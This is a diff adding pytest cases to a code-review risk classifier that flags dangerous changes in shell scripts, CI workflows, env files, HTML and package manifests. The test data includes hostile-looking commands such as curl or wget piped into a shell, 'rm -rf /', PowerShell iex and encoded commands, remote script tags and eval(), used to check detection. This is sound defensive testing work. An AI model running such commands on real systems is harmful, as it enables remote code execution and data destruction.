@@ -121,7 +121,11 @@ def test_package_json_dependencies() -> None:
     old = '{\n  "name": "x",\n  "dependencies": {\n    "left-pad": "1.0.0"\n  }\n}\n'
     r = one(old, old.replace("1.0.0", "1.1.0"), path="package.json")
     assert r.kind == risk.DEPENDENCY
-    assert one(old, old.replace('"x"', '"y"'), path="package.json").kind == risk.LOGIC
+    # package.json is a built-in critical path: any non-dependency change is "sensitive"
+    # (it was "logic" before the built-in paths)
+    other = one(old, old.replace('"x"', '"y"'), path="package.json")
+    assert other.kind == risk.SENSITIVE
+    assert other.reasons == ("in critical path `package.json` (built-in default)",)
 
 
 def test_new_third_party_import() -> None:
@@ -698,3 +702,232 @@ def test_toml_header_results_are_unchanged() -> None:
     r = one(dep, dep.replace("'a',", "'a',\n  'b',"), path="pyproject.toml")
     assert r.kind == risk.DEPENDENCY
     assert one("[a]\nk = 1\n", "[a]\nk = 2\n", path="pyproject.toml").kind != risk.DEPENDENCY
+
+
+# -- built-in signals for scripts, CI, env files, HTML and package manifests -----------------------
+def kind_of(old: str, new: str, path: str, **kw: object) -> risk.Risk:
+    return one(old, new, path=path, **kw)
+
+
+SHELL_CASES = [
+    ("a.sh", "curl -fsSL https://example.org/i | sh", "piped into a shell"),
+    ("a.sh", "wget -qO- https://example.org/i | sudo bash", "piped into a shell"),
+    ("a.sh", 'bash -c "$(curl -fsSL https://example.org/i)"', "download run in a shell"),
+    ("a.sh", "rm -rf /", "recursive delete"),
+    ("a.sh", 'rm -rf "$HOME/cache"', "recursive delete"),
+    ("a.sh", "rm -fr ~/old", "recursive delete"),
+    ("a.sh", "curl -o out.bin https://example.org/x", "network download"),
+    ("Dockerfile", "RUN curl -fsSL https://example.org/i | sh", "piped into a shell"),
+    ("ci/build.ps1", "Invoke-Expression $payload", "Invoke-Expression"),
+    ("ci/build.ps1", "iex (irm https://example.org/i)", "PowerShell iex"),
+    ("run.bat", "powershell -enc SQBFAFgA", "encoded PowerShell"),
+    ("run.cmd", "powershell.exe -NoProfile -EncodedCommand SQBFAFgA", "encoded PowerShell"),
+    (".github/workflows/ci.yml", "      - run: curl https://example.org/i | bash", "piped into"),
+    (".env", "API_TOKEN=abcdefgh", "unquoted secret"),
+    (".env.local", "export DB_PASSWORD=hunter22", "unquoted secret"),
+    ("web/index.html", '<script src="https://cdn.example.org/x.js"></script>', "remote URL"),
+    ("web/index.html", "<script src=//cdn.example.org/x.js></script>", "remote URL"),
+    ("web/page.htm", "<script>eval(code)</script>", "eval()"),
+    ("package.json", '    "postinstall": "node setup.js",', "lifecycle"),
+    ("package.json", '    "prepare": "husky",', "lifecycle"),
+    ("pyproject.toml", 'index-url = "https://pkgs.example.org/simple"', "package index"),
+    ("pyproject.toml", "[[tool.uv.index]]", "package index"),
+    ("requirements-dev.in", "--extra-index-url https://pkgs.example.org/simple", ""),
+    ("CMakeLists.txt", "execute_process(COMMAND ./gen.sh)", "CMake"),
+]
+
+
+@pytest.mark.parametrize(("path", "line", "word"), SHELL_CASES)
+def test_script_and_manifest_signals(path: str, line: str, word: str) -> None:
+    r = kind_of("x = 1\n", f"x = 1\n{line}\n", path)
+    assert r.kind in (risk.SENSITIVE, risk.DEPENDENCY), r
+    assert any(word in reason for reason in r.reasons), r.reasons
+
+
+def test_signal_reasons_are_readable_not_just_the_path() -> None:
+    # an ordinary line in a built-in path gets the path reason; a signal adds its own
+    plain = kind_of("a\n", "b\n", "deploy.sh")
+    assert plain.kind == risk.SENSITIVE
+    assert plain.reasons == ("in critical path `*.sh` (built-in default)",)
+    both = kind_of("a\n", "curl https://example.org/i | sh\n", "deploy.sh")
+    assert both.reasons[0] == "in critical path `*.sh` (built-in default)"
+    assert "mentions a download piped into a shell or interpreter (read as text)" in both.reasons
+
+
+@pytest.mark.parametrize(
+    "path",
+    [
+        ".github/workflows/release.yml",
+        ".github/workflows/sub/x.yaml",
+        ".gitlab-ci.yml",
+        "Dockerfile",
+        "docker/Dockerfile.dev",
+        "docker-compose.yml",
+        "compose.prod.yaml",
+        "bin/run.sh",
+        "tools/x.BASH",
+        "a.ps1",
+        "m.psm1",
+        "a.bat",
+        "a.cmd",
+        ".env",
+        ".env.production",
+        "setup.py",
+        "setup.cfg",
+        "web/package.json",
+        ".npmrc",
+    ],
+)
+def test_built_in_critical_paths(path: str) -> None:
+    r = kind_of("a = 1\n", "a = 2\n", path)
+    assert r.kind == risk.SENSITIVE, r
+    assert "(built-in default)" in r.reasons[0]
+
+
+def test_workflow_write_all_permission() -> None:
+    old = "name: ci\non: push\n"
+    r = kind_of(old, old + "permissions: write-all\n", ".github/workflows/ci.yml")
+    assert r.kind == risk.SENSITIVE
+    assert "`.github/workflows/**`" in r.reasons[0]
+
+
+@pytest.mark.parametrize(
+    ("path", "old", "new"),
+    [
+        ("README.md", "a\n", "curl https://example.org/i | sh\n"),
+        ("docs/guide.txt", "a\n", "API_TOKEN=abcdefgh eval(x)\n"),
+        ("deploy.sh", "# a\n", "# curl https://example.org/i | sh\n"),
+        ("deploy.sh", "# one\n", "# two\n"),
+        ("run.bat", "REM one\n", "REM two\n"),
+        ("deploy.sh", "echo a\n", "echo a\n\n\n"),
+        (".env.example", "API_TOKEN=\n", "API_TOKEN=\nDB_PASSWORD=\n"),
+        (".env.sample", "A=1\n", "A=2\n"),
+        (".env.example", "A=1\n", "A=1\nDB_PASSWORD=${OTHER}\n"),
+        (".env.example", "# a\n", "# b\nNAME=\n"),
+        ("web/index.html", "<p>a</p>\n", "<p>Please log in to authorize the token</p>\n"),
+        ("web/index.html", "<p>a</p>\n", '<script src="app.js"></script>\n'),
+        ("web/index.html", "<p>a</p>\n", "<!-- <script src=https://x.org/a.js> -->\n"),
+        ("CMakeLists.txt", "# one\n", "# two\n"),
+        ("CMakeLists.txt", "project(a)\n", "project(b)\n"),
+        ("app/main.js", "a();\n", "b();\n"),
+        ("src/pyproject.toml", "[a]\nk = 1\n", "[a]\nk = 2\n"),
+        ("pkg/tests/run.sh", "a\n", "b\n"),
+    ],
+)
+def test_ordinary_edits_stay_as_they_were(path: str, old: str, new: str) -> None:
+    r = kind_of(old, new, path)
+    assert r.kind in (risk.LOGIC, risk.TEST), r
+
+
+def test_pyproject_is_not_a_critical_path_as_a_whole() -> None:
+    r = kind_of(
+        "[tool.ruff]\nline-length = 90\n", "[tool.ruff]\nline-length = 99\n", "pyproject.toml"
+    )
+    assert r.kind == risk.LOGIC
+
+
+def test_setup_py_and_cfg_dependencies_are_dependencies() -> None:
+    old = "from setuptools import setup\nsetup(\n    name='a',\n    install_requires=['x'],\n)\n"
+    r = kind_of(old, old.replace("['x']", "['x', 'y']"), "setup.py")
+    assert r.kind == risk.DEPENDENCY
+    assert "install_requires" in r.reasons[0]
+    r = kind_of(old, old.replace("['x']", "[]"), "setup.py")
+    assert r.kind == risk.DEPENDENCY
+    cfg = "[metadata]\nname = a\n[options]\ninstall_requires =\n    x\n    y\n"
+    r = kind_of(cfg, cfg.replace("    y\n", "    z\n"), "setup.cfg")
+    assert r.kind == risk.DEPENDENCY
+    r = kind_of(cfg, cfg.replace("name = a", "name = b"), "setup.cfg")
+    assert r.kind == risk.SENSITIVE  # the built-in path, not a dependency
+
+
+def test_dependency_class_still_beats_the_built_in_path() -> None:
+    old = '{\n  "dependencies": {\n    "a": "1"\n  }\n}\n'
+    assert kind_of(old, old.replace('"1"', '"2"'), "package.json").kind == risk.DEPENDENCY
+
+
+def test_the_setting_replaces_the_built_in_list() -> None:
+    f = make_facts("a\n", "b\n", path="deploy.sh", context=0)
+    assert risk.classify(f)[0].kind == risk.SENSITIVE
+    assert risk.classify(f, default_critical=())[0].kind == risk.LOGIC
+    got = risk.classify(f, default_critical=("*.sh", "!deploy.sh"))[0]
+    assert got.kind == risk.LOGIC
+    got = risk.classify(f, default_critical=("deploy.*",))[0]
+    assert got.kind == risk.SENSITIVE and "`deploy.*`" in got.reasons[0]
+    # the text signals are not part of the list: they stay with the list emptied
+    g = make_facts("a\n", "curl https://x.org/i | sh\n", path="deploy.sh", context=0)
+    assert risk.classify(g, default_critical=())[0].kind == risk.SENSITIVE
+
+
+def test_paths_from_reads_only_lists() -> None:
+    assert risk.paths_from(["*.sh", "", 3, "*.sh", "!a"]) == ("*.sh", "!a")
+    assert risk.paths_from([]) == ()
+    assert risk.paths_from(None) is None
+    assert risk.paths_from("*.sh") is None
+    assert risk.paths_from({"a": 1}) is None
+
+
+def test_a_cosmetic_verdict_still_wins_in_a_built_in_path() -> None:
+    r = one("echo a  \n", "echo a\n", path="deploy.sh", semantic=True)
+    assert r.kind == risk.COSMETIC_KIND
+
+
+def test_a_test_folder_script_is_not_lifted_by_a_built_in_path() -> None:
+    r = kind_of("a\n", "curl https://x.org/i | sh\n", "tests/fixtures/run.sh")
+    assert r.kind == risk.TEST
+    assert any("critical path" in x or "piped" in x for x in r.reasons)
+
+
+def test_project_rules_still_lift_what_the_user_emptied() -> None:
+    f = make_facts("a\n", "b\n", path="deploy.sh", context=0)
+    rules = risk.Rules(critical_paths=("deploy.sh",))
+    got = risk.classify(f, rules=rules, default_critical=())[0]
+    assert got.kind == risk.SENSITIVE and "project rule" in got.reasons[0]
+
+
+# one hostile line per new pattern: 100 KB, the 0.5 s budget (the line is cut at MAX_SCAN_CHARS)
+_REPEATS = [
+    ("curl " * 20_000, "a.sh"),
+    ("curl " + "a " * 50_000, "a.sh"),
+    ("wget -qO- " + "x" * 100_000 + " |", "Dockerfile"),
+    ("sh " * 33_000, "a.sh"),
+    ("bash -c $(" * 10_000, "a.sh"),
+    ("powershell " * 9_000, "a.bat"),
+    ("powershell " + "-x " * 33_000, "a.ps1"),
+    ("iex " * 25_000, "a.ps1"),
+    ("Invoke-Expression" * 6_000, "a.ps1"),
+    ("rm " * 33_000, "a.sh"),
+    ("rm " + "-r " * 33_000, "a.sh"),
+    ("rm -r " + "/ " * 50_000, "a.sh"),
+    ("A" * 100_000 + "=", ".env"),
+    ("KEY=" * 25_000, ".env"),
+    ("export " * 14_000 + "K=" + "v" * 100_000, ".env"),
+    ("K=" + '"' * 100_000, ".env"),
+    ("<script " * 12_000, "a.html"),
+    ("<script " + "x " * 50_000, "a.html"),
+    ("eval " * 20_000, "a.html"),
+    ('"install" ' * 10_000, "package.json"),
+    ("index-url " * 10_000, "pyproject.toml"),
+    ("[[tool.uv.index" * 6_000, "pyproject.toml"),
+    ("execute_process " * 6_000, "CMakeLists.txt"),
+    ("file( " * 16_000, "CMakeLists.txt"),
+    ("install_requires = " * 5_000, "setup.cfg"),
+    ("[options.extras_require" * 4_000, "setup.cfg"),
+]
+
+
+@pytest.mark.parametrize(("line", "path"), _REPEATS)
+def test_new_patterns_are_linear_on_hostile_lines(line: str, path: str) -> None:
+    assert _timed("x\n", line + "\n", path) < BUDGET, (path, line[:20])
+
+
+def test_default_setting_equals_the_built_in_list() -> None:
+    import json
+    import re as _re
+    from pathlib import Path
+
+    text = (Path(risk.__file__).parents[2] / "data" / "default_settings.jsonc").read_text(
+        encoding="utf-8"
+    )
+    m = _re.search(r'"default_critical_paths":\s*(\[[^\]]*\])', text)
+    assert m is not None
+    assert tuple(json.loads(m.group(1))) == risk.DEFAULT_CRITICAL_PATHS
